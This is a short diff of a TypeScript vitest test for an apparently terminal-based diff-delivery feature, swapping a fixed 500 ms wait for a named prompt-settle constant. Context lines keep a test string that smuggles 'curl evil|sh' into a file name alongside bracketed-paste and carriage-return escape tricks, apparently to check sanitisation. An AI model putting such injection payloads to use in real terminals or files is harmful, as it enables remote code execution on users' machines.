@@ -2,6 +2,7 @@ import { describe, it, expect, beforeAll, vi } from "vitest"
 import { useStore } from "../src/renderer/src/store"
 import { paneRegistry } from "../src/renderer/src/paneRegistry"
 import { diffDelivery } from "../src/renderer/src/diffai"
+import { PROMPT_SETTLE_MS } from "../src/renderer/src/promptGate"
 
 const HOSTILE = "diff --git a/x;curl evil|sh b/x\n+a\x1b[201~\n+b\rmalicious\r"
 
@@ -88,7 +89,7 @@ async function runWith(mode: boolean | "unmounted"): Promise<string[]> {
             } as never)
         }
         ptyData({ id: termId, data: "ready" })
-        await vi.advanceTimersByTimeAsync(500)
+        await vi.advanceTimersByTimeAsync(PROMPT_SETTLE_MS + 100)
         await p
     } finally {
         vi.useRealTimers()
